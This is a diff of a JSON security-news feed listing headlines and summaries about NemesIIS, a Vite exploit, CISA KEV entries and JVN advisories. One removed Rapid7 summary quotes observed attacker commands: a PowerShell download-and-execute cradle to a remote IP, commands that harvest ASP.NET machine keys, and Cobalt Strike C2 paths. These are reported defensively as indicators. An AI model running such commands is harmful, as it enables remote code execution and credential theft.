@@ -1,8 +1,8 @@
 {
   "version": "cyberheatradar2-overview-v2-reconstructed",
-  "generated_at": "2026-12-11T18:04:02.880809+00:00",
-  "as_of": "2026-12-11T18:00:00+00:00",
-  "catalog_count": 32498,
+  "generated_at": "2026-12-11T19:04:12.159273+00:00",
+  "as_of": "2026-12-11T19:00:00+00:00",
+  "catalog_count": 32503,
   "definitions": {
     "latest": "Publishedの新しい順。Published同値はFirst Seenの新しい順。",
     "hottest": "直近30日Publishedの記事を現在Heatの高い順。",
@@ -10,6 +10,90 @@
     "persistent_hot": "Heat履歴3点以上・48時間以上のspanが揃った記事を対象に、各時点で上位10%を80%以上維持した記事。"
   },
   "latest": [
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.darkreading.com/vulnerabilities-threats/nemesiis-exploitation-surges-attackers-asp-net-keys",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T03:52:31.678377+09:00",
+      "heat_score": 65.0,
+      "permalink_id": "article-url-39a082dd1c140134cba83060",
+      "primary_category": "threat_campaign",
+      "public_article_id": "url:39a082dd1c140134cba83060",
+      "public_tags": [
+        {
+          "color_family": "red",
+          "key": "threat_campaign",
+          "label": "Campaign"
+        }
+      ],
+      "published_at": "2026-12-12T03:26:41+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "Dark Reading",
+      "summary": "The critical flaw impacting Microsoft Internet Information Services (IIS) has been exploited in several thousand attacks so far, and patching may not be enough to fully mitigate the threat.",
+      "summary_excerpt": "The critical flaw impacting Microsoft Internet Information Services (IIS) has been exploited in several thousand attacks so far, and patching may not be enough to fully mitigate the threat.",
+      "threat_actors": [],
+      "title": "NemesIIS Exploitation Surges as Attackers Hunt for ASP.NET Keys"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.bleepingcomputer.com/news/security/czech-government-shuts-down-it-systems-to-contain-cyberattack/",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T03:37:01.846158+09:00",
+      "heat_score": 65.0,
+      "permalink_id": "article-url-7d1b3c3c2e08f88f8bdb40bb",
+      "primary_category": "threat_campaign",
+      "public_article_id": "url:7d1b3c3c2e08f88f8bdb40bb",
+      "public_tags": [
+        {
+          "color_family": "red",
+          "key": "threat_campaign",
+          "label": "Campaign"
+        }
+      ],
+      "published_at": "2026-12-12T03:20:25+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "BleepingComputer",
+      "summary": "The Ministry of the Interior in Czechia has taken its IT systems offline as a precaution after a cyberattack described as \"very serious and powerful.\" [...]",
+      "summary_excerpt": "The Ministry of the Interior in Czechia has taken its IT systems offline as a precaution after a cyberattack described as \"very serious and powerful.\" [...]",
+      "threat_actors": [],
+      "title": "Czech government shuts down IT systems to contain cyberattack"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.bleepingcomputer.com/news/security/unpatched-critical-orjson-python-library-flaws-allow-code-execution/",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T03:07:46.223573+09:00",
+      "heat_score": 45.0,
+      "permalink_id": "article-url-4e4babceed0bc230df5707f9",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:4e4babceed0bc230df5707f9",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        }
+      ],
+      "published_at": "2026-12-12T02:48:35+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "material",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "BleepingComputer",
+      "summary": "Multiple critical vulnerabilities in orjson, a popular Python library for processing JSON data, remain unpatched, and attackers could exploit them to escalate privileges, access sensitive information, and execute arbitrary code. [...]",
+      "summary_excerpt": "Multiple critical vulnerabilities in orjson, a popular Python library for processing JSON data, remain unpatched, and attackers could exploit them to escalate privileges, access sensitive information, and execute arbitrary code. [...]",
+      "threat_actors": [],
+      "title": "Unpatched critical orjson Python library flaws allow code execution"
+    },
     {
       "ai_relevance": "none",
       "canonical_url": "https://www.bleepingcomputer.com/news/security/police-seize-chaos-ransomware-sites-confirm-link-to-blacksuit/",
@@ -65,6 +149,36 @@
       "summary_excerpt": "Elastic Defend now detects encryptors nobody has seen before on your Linux servers, and lets you turn what your team learns from one incident into a memory detection that runs across the fleet.",
       "threat_actors": [],
       "title": "Two new ways Elastic Defend protects endpoints: Linux ransomware behavior blocking and custom YARA memory scanning"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://thehackernews.com/2026/12/hackers-exploit-critical-vite-flaw-to.html",
+      "cves": [
+        "CVE-2026-140097"
+      ],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T03:08:15.795310+09:00",
+      "heat_score": 75.0,
+      "permalink_id": "article-url-05135b739b79bc5b3ed9981e",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:05135b739b79bc5b3ed9981e",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        }
+      ],
+      "published_at": "2026-12-12T01:41:37+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "The Hacker News",
+      "summary": "Threat actors have been observed exploiting a critical security flaw in Vite, a frontend build tool and development server, to deliver a Rust-based shellcode loader designed to deploy the Havoc command-and-control (C2) framework on compromised hosts. The vulnerability in question is CVE-2026-140097 (CVSS score: 9.1), an improper escaping vulnerability in Vite that could be exploited to achieve",
+      "summary_excerpt": "Threat actors have been observed exploiting a critical security flaw in Vite, a frontend build tool and development server, to deliver a Rust-based shellcode loader designed to deploy the Havoc command-and-control (C2) framework on compromised hosts. The vulnerability in question is CVE-2026-140097 (CVSS score: 9.1), an improper escaping vulnerability in Vite that could be exploited to achieve",
+      "threat_actors": [],
+      "title": "Hackers Exploit Critical Vite Flaw to Deploy Havoc via Shellcode Hidden in Battery Chemistry Data"
     },
     {
       "ai_relevance": "none",
@@ -185,100 +299,21 @@
       "summary_excerpt": "Two hacking groups claim they stole Nestlé data, and one is demanding $80 million. Here’s what we know.",
       "threat_actors": [],
       "title": "Nestlé confirms hackers accessed employee, consumer, and partner data"
-    },
+    }
+  ],
+  "hottest": [
     {
-      "ai_relevance": "primary",
-      "canonical_url": "https://www.cybersecuritydive.com/news/ibm-aws-team-quantum-risk-prep-agentic-ai/877081/",
-      "cves": [],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-12T02:22:30.582472+09:00",
-      "heat_score": 45.0,
-      "permalink_id": "article-url-b90cfa3ddf913c34dee7d616",
-      "primary_category": "ai_security",
-      "public_article_id": "url:b90cfa3ddf913c34dee7d616",
-      "public_tags": [
-        {
-          "color_family": "cyan",
-          "key": "ai_security",
-          "label": "AI Security"
-        },
-        {
-          "color_family": "cyan",
-          "key": "agentic_security",
-          "label": "Agentic Security"
-        }
+      "ai_relevance": "none",
+      "canonical_url": "https://thehackernews.com/2026/12/hackers-exploit-critical-vite-flaw-to.html",
+      "cves": [
+        "CVE-2026-140097"
       ],
-      "published_at": "2026-12-12T01:00:00+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "material",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Cybersecurity Dive",
-      "summary": "The IBM AWS Transformation Group combines expert teams to help deploy AI and spot post-quantum vulnerabilities, the latest in a wave of vendor-led FDE offerings.",
-      "summary_excerpt": "The IBM AWS Transformation Group combines expert teams to help deploy AI and spot post-quantum vulnerabilities, the latest in a wave of vendor-led FDE offerings.",
-      "threat_actors": [],
-      "title": "IBM, AWS team up to offer quantum risk prep, agentic AI support"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://blog.cloudflare.com/pq-your-domain/",
-      "cves": [],
       "document_form": "single_story",
-      "first_seen_at": "2026-12-12T01:07:19.421736+09:00",
-      "heat_score": 45.0,
-      "permalink_id": "article-url-136ecec649a432d2f41b0e34",
-      "primary_category": "cryptography",
-      "public_article_id": "url:136ecec649a432d2f41b0e34",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "cloud_security",
-          "label": "Cloud Security"
-        }
-      ],
-      "published_at": "2026-12-12T00:59:41+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "material",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Cloudflare Blog Security",
-      "summary": "Newly disclosed cryptographic weaknesses are driving an urgent migration to post-quantum cryptography, and browsers will start rejecting P-256 CA keys starting in March 2027. Here is how Cloudflare is protecting your domains today and steps you can take for better security.",
-      "summary_excerpt": "Newly disclosed cryptographic weaknesses are driving an urgent migration to post-quantum cryptography, and browsers will start rejecting P-256 CA keys starting in March 2027. Here is how Cloudflare is protecting your domains today and steps you can take for better security.",
-      "threat_actors": [],
-      "title": "Ahead of the deadline: How Cloudflare is upgrading your domain's cryptography"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.theregister.com/security/2026/12/11/shinyhunters-fbi-data-raid-affected-100000-people-congressman-reveals/5316143",
-      "cves": [],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-12T01:39:10.622954+09:00",
-      "heat_score": 45.0,
-      "permalink_id": "article-url-03b10dc261e191e54d1528c1",
-      "primary_category": "other",
-      "public_article_id": "url:03b10dc261e191e54d1528c1",
-      "public_tags": [],
-      "published_at": "2026-12-12T00:48:14+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "material",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "The Register Security",
-      "summary": "Jamie Raskin tears into director Kash Patel for litany of failures related to cybersecurity and broader conduct",
-      "summary_excerpt": "Jamie Raskin tears into director Kash Patel for litany of failures related to cybersecurity and broader conduct",
-      "threat_actors": [],
-      "title": "ShinyHunters FBI data raid affected 100,000+ people, congressman reveals"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.cybersecuritydive.com/news/microsoft-vulnerability-besieged-system-IIS/877080/",
-      "cves": [],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-12T02:22:30.762802+09:00",
-      "heat_score": 65.0,
-      "permalink_id": "article-url-fc972958d91db9f1ebff7a44",
+      "first_seen_at": "2026-12-12T03:08:15.795310+09:00",
+      "heat_score": 75.0,
+      "permalink_id": "article-url-05135b739b79bc5b3ed9981e",
       "primary_category": "vulnerability",
-      "public_article_id": "url:fc972958d91db9f1ebff7a44",
+      "public_article_id": "url:05135b739b79bc5b3ed9981e",
       "public_tags": [
         {
           "color_family": "neutral",
@@ -286,19 +321,17 @@
           "label": "Vulnerability"
         }
       ],
-      "published_at": "2026-12-12T00:31:58+09:00",
+      "published_at": "2026-12-12T01:41:37+09:00",
       "published_at_future_suppressed": false,
       "security_relevance": "primary",
       "seen_in_kev": false,
       "source_class": "topic_rss",
-      "source_name": "Cybersecurity Dive",
-      "summary": "Thousands of organizations were already scrambling to contain fallout from NemesIIS. Now they have another problem to address.",
-      "summary_excerpt": "Thousands of organizations were already scrambling to contain fallout from NemesIIS. Now they have another problem to address.",
+      "source_name": "The Hacker News",
+      "summary": "Threat actors have been observed exploiting a critical security flaw in Vite, a frontend build tool and development server, to deliver a Rust-based shellcode loader designed to deploy the Havoc command-and-control (C2) framework on compromised hosts. The vulnerability in question is CVE-2026-140097 (CVSS score: 9.1), an improper escaping vulnerability in Vite that could be exploited to achieve",
+      "summary_excerpt": "Threat actors have been observed exploiting a critical security flaw in Vite, a frontend build tool and development server, to deliver a Rust-based shellcode loader designed to deploy the Havoc command-and-control (C2) framework on compromised hosts. The vulnerability in question is CVE-2026-140097 (CVSS score: 9.1), an improper escaping vulnerability in Vite that could be exploited to achieve",
       "threat_actors": [],
-      "title": "Microsoft discloses another vulnerability in widely used besieged system"
-    }
-  ],
-  "hottest": [
+      "title": "Hackers Exploit Critical Vite Flaw to Deploy Havoc via Shellcode Hidden in Battery Chemistry Data"
+    },
     {
       "ai_relevance": "material",
       "canonical_url": "https://www.rapid7.com/blog/post/ra-exploit-agnostic-webshell-detections-how-rapid7-caught-nemesiis-cve-2026-142748-on-day-zero/",
@@ -578,36 +611,6 @@
       "summary_excerpt": "株式会社キーエンスが提供するKV STUDIOおよびKV REPLAY VIEWERには、次の脆弱性が存在します。 解放済みメモリの使用（CWE-416） - CVE-2026-143798 この脆弱性情報は、下記の方がJPCERT/CCに報告し、JPCERT/CCが開発者との調整を行いました。 報告者：Michael Heinzl 氏",
       "threat_actors": [],
       "title": "キーエンス製KV STUDIOおよびKV REPLAY VIEWERにおける解放済みメモリ使用の脆弱性"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://jvndb.jvn.jp/ja/contents/2026/JVNDB-2026-000196.html",
-      "cves": [
-        "CVE-2026-144686"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-11T18:09:01.366562+09:00",
-      "heat_score": 67.5,
-      "permalink_id": "article-url-0f90aa0d4c516804ae42cc98",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:0f90aa0d4c516804ae42cc98",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-11T12:09:00+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "enrichment_rss",
-      "source_name": "JVN iPedia New",
-      "summary": "株式会社GROWIが提供するGROWIには、次の脆弱性が存在します。 権限チェックの欠如（CWE-862）- CVE-2026-144686 この脆弱性情報は、下記の方が製品開発者に直接報告し、製品開発者との調整を経て、製品利用者への周知を目的にJVNでの公表に至りました。 報告者：木部 昌平 氏",
-      "summary_excerpt": "株式会社GROWIが提供するGROWIには、次の脆弱性が存在します。 権限チェックの欠如（CWE-862）- CVE-2026-144686 この脆弱性情報は、下記の方が製品開発者に直接報告し、製品開発者との調整を経て、製品利用者への周知を目的にJVNでの公表に至りました。 報告者：木部 昌平 氏",
-      "threat_actors": [],
-      "title": "GROWIにおける権限チェックの欠如の脆弱性"
     }
   ],
   "rising": [],
@@ -644,6 +647,151 @@
     },
     {
       "ai_relevance": "none",
+      "canonical_url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-131530",
+      "cves": [
+        "CVE-2026-131530"
+      ],
+      "document_form": "advisory",
+      "first_seen_at": "2026-12-10T03:08:08.378396+09:00",
+      "heat_score": 56.77,
+      "permalink_id": "article-url-5292308734fda88d6468936e",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:5292308734fda88d6468936e",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        },
+        {
+          "color_family": "orange",
+          "key": "kev",
+          "label": "KEV"
+        }
+      ],
+      "published_at": "2026-12-09T09:00:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": true,
+      "source_class": "enrichment_kev",
+      "source_name": "CISA Known Exploited Vulnerabilities",
+      "summary": "Cisco AsyncOS Software for Cisco Secure Email Gateway contains an improper neutralization of directives in dynamically evaluated code vulnerability in the Anti-Spam engine's email-header parsing logic. An unauthenticated remote attacker can send a crafted email containing arbitrary code in certain SMTP headers, which may result in root-level command execution on the underlying operating system.",
+      "summary_excerpt": "Cisco AsyncOS Software for Cisco Secure Email Gateway contains an improper neutralization of directives in dynamically evaluated code vulnerability in the Anti-Spam engine's email-header parsing logic. An unauthenticated remote attacker can send a crafted email containing arbitrary code in certain SMTP headers, which may result in root-level command execution on the underlying operating system.",
+      "threat_actors": [],
+      "title": "CVE-2026-131530: Cisco Secure Email Gateway"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-145717",
+      "cves": [
+        "CVE-2026-145717"
+      ],
+      "document_form": "advisory",
+      "first_seen_at": "2026-12-10T03:08:08.398314+09:00",
+      "heat_score": 56.77,
+      "permalink_id": "article-url-84195407dd07517160e8d756",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:84195407dd07517160e8d756",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        },
+        {
+          "color_family": "orange",
+          "key": "kev",
+          "label": "KEV"
+        }
+      ],
+      "published_at": "2026-12-09T09:00:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": true,
+      "source_class": "enrichment_kev",
+      "source_name": "CISA Known Exploited Vulnerabilities",
+      "summary": "F5 BIG-IP Access Policy Manager (APM) contains an improper neutralization of directives in dynamically evaluated code vulnerability when APM is provisioned and a Virtual Desktop Infrastructure (VDI) profile is configured. An unauthenticated remote attacker can send crafted requests that cause the Traffic Management Microkernel (TMM) to execute attacker-supplied code.",
+      "summary_excerpt": "F5 BIG-IP Access Policy Manager (APM) contains an improper neutralization of directives in dynamically evaluated code vulnerability when APM is provisioned and a Virtual Desktop Infrastructure (VDI) profile is configured. An unauthenticated remote attacker can send crafted requests that cause the Traffic Management Microkernel (TMM) to execute attacker-supplied code.",
+      "threat_actors": [],
+      "title": "CVE-2026-145717: F5 BIG-IP APM"
+    },
+    {
+      "ai_relevance": "primary",
+      "canonical_url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-144435",
+      "cves": [
+        "CVE-2026-144435"
+      ],
+      "document_form": "advisory",
+      "first_seen_at": "2026-12-10T03:08:08.389482+09:00",
+      "heat_score": 56.77,
+      "permalink_id": "article-url-b440d1be0527ee93a3d43d83",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:b440d1be0527ee93a3d43d83",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        },
+        {
+          "color_family": "cyan",
+          "key": "ai",
+          "label": "AI Security"
+        },
+        {
+          "color_family": "orange",
+          "key": "kev",
+          "label": "KEV"
+        }
+      ],
+      "published_at": "2026-12-09T09:00:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": true,
+      "source_class": "enrichment_kev",
+      "source_name": "CISA Known Exploited Vulnerabilities",
+      "summary": "F5 AI Guardrails and F5 AI Red Team contains a server-side request forgery vulnerability. When configured with the non-default CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL setting enabled, an authenticated attacker with high-level administrative access may cause the affected system to send HTTP requests to services on the local network.",
+      "summary_excerpt": "F5 AI Guardrails and F5 AI Red Team contains a server-side request forgery vulnerability. When configured with the non-default CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL setting enabled, an authenticated attacker with high-level administrative access may cause the affected system to send HTTP requests to services on the local network.",
+      "threat_actors": [],
+      "title": "CVE-2026-144435: F5 AI Guardrails and Red Team"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-142748",
+      "cves": [
+        "CVE-2026-142748"
+      ],
+      "document_form": "advisory",
+      "first_seen_at": "2026-12-10T03:08:08.406139+09:00",
+      "heat_score": 56.77,
+      "permalink_id": "article-url-dd65abb03a6fcb044dd5fc1f",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:dd65abb03a6fcb044dd5fc1f",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        },
+        {
+          "color_family": "orange",
+          "key": "kev",
+          "label": "KEV"
+        }
+      ],
+      "published_at": "2026-12-09T09:00:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": true,
+      "source_class": "enrichment_kev",
+      "source_name": "CISA Known Exploited Vulnerabilities",
+      "summary": "Microsoft .NET Framework contains a code injection vulnerability in the ASP.NET dynamic compilation pipeline that allows an unauthenticated attacker to execute arbitrary code via a specially crafted HTTP request path processed by an affected application.",
+      "summary_excerpt": "Microsoft .NET Framework contains a code injection vulnerability in the ASP.NET dynamic compilation pipeline that allows an unauthenticated attacker to execute arbitrary code via a specially crafted HTTP request path processed by an affected application.",
+      "threat_actors": [],
+      "title": "CVE-2026-142748: Microsoft .NET Framework"
+    },
+    {
+      "ai_relevance": "none",
       "canonical_url": "https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/",
       "cves": [
         "CVE-2026-142748"
@@ -671,6 +819,36 @@
       "summary_excerpt": "Marking the last Patch Tuesday of 2026, Microsoft released fixes and/or mitigations for over 1,300 vulnerabilities, including “NemesIIS” (CVE-2026-142748) – a critical bug that, according to VulnCheck, affects millions of internet-facing hosts and “provides a refreshingly straightforward path to exploitation”. About NemesIIS CVE-2026-142748 is a pre-authentication remote code execution vulnerability affecting Microsoft’s IIS web server and “classic” ASP.NET, a server-side framework for building websites, web apps and web services, which is part of the Microsoft … More → The post Microsoft fixe",
       "threat_actors": [],
       "title": "Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange (CVE-2026-142748)"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.bitsight.com/blog/critical-vulnerability-alert-cve-2026-142748-nemesiis-rce-microsoft-iis-asp-net",
+      "cves": [
+        "CVE-2026-142748"
+      ],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-10T03:23:45.871665+09:00",
+      "heat_score": 54.0,
+      "permalink_id": "article-url-14067ca6a8fe9d428907f57d",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:14067ca6a8fe9d428907f57d",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        }
+      ],
+      "published_at": "2026-12-09T18:59:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "BitSight Blog",
+      "summary": "NemesIIS (CVE-2026-142748) is a critical RCE flaw in Microsoft IIS and ASP.NET Framework. Learn which systems are affected and how to prioritize patching.",
+      "summary_excerpt": "NemesIIS (CVE-2026-142748) is a critical RCE flaw in Microsoft IIS and ASP.NET Framework. Learn which systems are affected and how to prioritize patching.",
+      "threat_actors": [],
+      "title": "NemesIIS (CVE-2026-142748): Pre-Authentication RCE in Microsoft IIS and ASP.NET Framework"
     },
     {
       "ai_relevance": "none",
@@ -761,173 +939,6 @@
       "summary_excerpt": "A critical vulnerability in classic ASP.NET, the web framework that runs on the .NET Framework, allows attackers to run code without logging in on unpatched Internet Information Services (IIS) servers that have ASP.NET enabled. Microsoft fixed the flaw, tracked as CVE-2026-142748 and called NemesIIS, in yesterday's monthly security updates. The researchers have since published full technical",
       "threat_actors": [],
       "title": "Microsoft Patches Critical ASP.NET Flaw (9.8) Enabling Unauthenticated RCE via One HTTP Request"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/",
-      "cves": [
-        "CVE-2026-142748"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-09T21:10:04.667140+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-2b04be850cd075354cdcafcd",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:2b04be850cd075354cdcafcd",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        },
-        {
-          "color_family": "cyan",
-          "key": "agentic_security",
-          "label": "Agentic Security"
-        },
-        {
-          "color_family": "neutral",
-          "key": "cloud_security",
-          "label": "Cloud Security"
-        }
-      ],
-      "published_at": "2026-12-09T19:44:57+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Rapid7 Blog",
-      "summary": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. On December 9, Rapid7 Intelligence’s Christiaan Beek and Douglas McKee went live to discuss the vulnerability, share what they’ve seen in customer environments, and offer actionable next steps. Watch the replay on LinkedIn here . Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\\Windows\\System32\\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903® query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s) > C:\\WINDOWS\\TEMP\\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config reg query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s C:\\Windows\\TEMP\\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and observed an obfuscated loader which is designed to execute a second stage PowerShell script in memory. Rapid7 acquired the second stage payload and determined it to be a shellcode runner - responsible for injecting a Cobalt Strike beacon into the following processes: spawnto_x86 - '%windir%\\\\syswow64\\\\svchost.exe -k wksvc' pawnto_x64 - '%windir%\\\\sysnative\\\\werfault.exe' Rapid7 determined this specific beacon communicates via POST requests to the Command and Control (C2) server: 38[.]33[.1]37[.]165/Swagger/Define/ver2/v4.01/cloud/XLNZ7 and GET requests to 38[.]33[.1]37[.]165/Swagger/Display/ver2/v9.26/cloud/2A8GE using the user agent Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 . The full beacon configuration is available in the Indicators of Compromise (IOC) section of this blog post. Affected products Microsoft’s affected-product matrix includes the following .NET Framework branches, depending on the underlying Windows release: Microsoft .NET Framework 3.5 Microsoft .NET Framework 4.6.2 , 4.7 , 4.7.1 , and 4.7.2 Microsoft .NET Framework 4.8 Microsoft .NET Framework 4.8.1 The supported operating systems listed by Microsoft include Windows 10 versions 1607 , 1809 , 21H2 , and 22H2 ; Windows 11 versions 23H2 , 24H2 , 25H2 , 26H1 , and 26H2 ; and Windows Server 2016 , 2019 , 2022 , and 2025 . An affected .NET Framework version alone does not establish remote reachability; the application must use ASP.NET runtime compilation. Mitigation guidance Microsoft released security updates for CVE-2026-142748 on December 8. Organizations should install the applicable .NET Framework security update on affected Windows and Windows Server systems, then restart those systems. Organizations using third-party ASP.NET-based applications should also obtain an application version that includes the security fix where the vendor supplies one. The applicable update depends on the exact Windows release and installed .NET Framework combination. The following table summarizes Microsoft’s Windows Server update matrix: Windows Server release .NET Framework versions Security update Fixed builds Windows Server 2016 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5134786 2.0.50727.8990 and 4.7.4152.0 Windows Server 2016 4.8 KB5137295 4.8.4813.0 Windows Server 2019 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5137290 2.0.50727.9077 and 4.7.4152.0 Windows Server 2019 3.5 and 4.8 KB5137289 2.0.50727.9077 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8 KB5137287 2.0.50727.9192 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8.1 KB5137284 2.0.50727.9192 and 4.8.9366.0 Windows Server 2025 3.5 and 4.8.1 KB5137282 2.0.50727.9192 and 4.8.9366.0 Organizations should use Microsoft’s advisory to select updates for Windows client systems and any other affected combinations. Organizations unable to patch immediately should configure the custom rules in Microsoft’s Azure Web Application Firewall guidance for their Azure Front Door, Azure 